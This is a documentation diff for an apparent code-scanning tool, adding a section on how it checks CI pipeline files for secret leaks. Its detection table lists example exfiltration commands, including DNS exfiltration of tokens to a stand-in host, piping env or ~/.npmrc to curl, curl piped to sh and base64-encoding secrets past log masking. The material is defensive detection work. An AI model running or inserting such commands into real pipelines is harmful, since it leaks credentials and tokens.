@@ -565,6 +565,30 @@ that reads `~/.aws/credentials`, logs only its length and calls an unrelated `fe
 would get past a check that wanted to see it reach the request. The IR names the file, never its content: Sentinel-IR
 reads the code it is given and never opens the credential file.
 
+## CI pipeline files (0.5.29)
+
+`.gitlab-ci.yml`, `.github/workflows/*.yml`, `.circleci/config.yml`, `azure-pipelines.yml`,
+`bitbucket-pipelines.yml`, `.buildkite/pipeline.yml` and `Jenkinsfile` are not parsed: their
+commands are checked with the same text patterns as an unsupported script, `analysisStatus` stays
+`incomplete` and `facts.reason` says `CI pipeline configuration: checked with text patterns only,
+not parsed`. What the patterns find is in `forbidden`:
+
+| Name | Risk | Example |
+|---|---|---|
+| `secrets_dump` | critical | every secret at once: `${{ toJSON(secrets) }}` |
+| `dns_exfiltration` | critical | a secret in a DNS query name: `nslookup ${{ secrets.NPM_TOKEN }}.x.example`, `dig $API_TOKEN.x.example` |
+| `env_exfiltration`, `credential_exfiltration`, `pipe_to_shell`, `reverse_shell` | critical | as in a script: `env \| curl -d @-`, `cat ~/.npmrc \| curl -d @-`, `curl … \| sh` |
+| `secret_to_log` | high | a secret encoded on its way to the log, past log masking: `echo ${{ secrets.NPM_TOKEN }} \| base64` |
+| `secret_to_network` | medium | a secret on a `curl` / `wget` command line: `curl -H "JOB-TOKEN: $CI_JOB_TOKEN" …` |
+
+A secret is `${{ secrets.NAME }}`, `${{ github.token }}`, Azure `$(System.AccessToken)`,
+PowerShell `$env:API_KEY` or a variable named like a token, secret, password, API key or
+credentials. In a pipeline a token on a `curl` line is how a deploy logs in, so it is named
+(`secret_to_network`) but stays medium; in a script it is `env_exfiltration` (critical) as before.
+`chmod +x`, `crontab` or writing `~/.ssh` do not count as persistence in a pipeline: the runner is
+thrown away after the job. Not seen: a secret handed to another action (`with: token: ${{ secrets.X }}`),
+what a called script or action does, and values that move between jobs or steps.
+
 ## Limitations
 
 - JavaScript, TypeScript, Python and Rust only; one file at a time — capabilities split across files are not
